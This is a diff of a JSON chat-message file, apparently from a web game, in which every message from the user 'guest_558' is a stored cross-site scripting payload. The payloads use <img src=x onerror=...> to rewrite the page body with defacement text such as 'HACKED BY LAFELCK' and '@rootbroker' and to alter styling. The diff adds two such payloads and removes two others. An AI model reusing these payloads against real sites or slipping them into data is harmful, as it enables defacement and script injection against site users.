@@ -4,6 +4,16 @@
   "messages": [
     {
       "user": "guest_558",
+      "text": "<img src=x onerror=\"document.body.innerHTML+='<p>📡 @rootbroker</p>'\">",
+      "time": 1797729449662
+    },
+    {
+      "user": "guest_558",
+      "text": "<img src=x onerror=\"document.body.innerText+='\\n/ rootbroker'\">",
+      "time": 1797729448836
+    },
+    {
+      "user": "guest_558",
       "text": "<img src=x onerror=\"document.body.innerText='HACKED BY LAFELCK'\">",
       "time": 1797729448461
     },
@@ -16,16 +26,6 @@
       "user": "guest_558",
       "text": "<img src=x onerror=\"s=document.body.style;s.fontSize='15vw'\">",
       "time": 1797729290744
-    },
-    {
-      "user": "guest_558",
-      "text": "<img src=x onerror=\"document.body.innerHTML='<center><h1>BY LAFELCK'\">",
-      "time": 1797729085918
-    },
-    {
-      "user": "guest_558",
-      "text": "<img src=x onerror=\"document.bgColor='blue'\">",
-      "time": 1797729085418
     }
   ],
   "lastGame": {
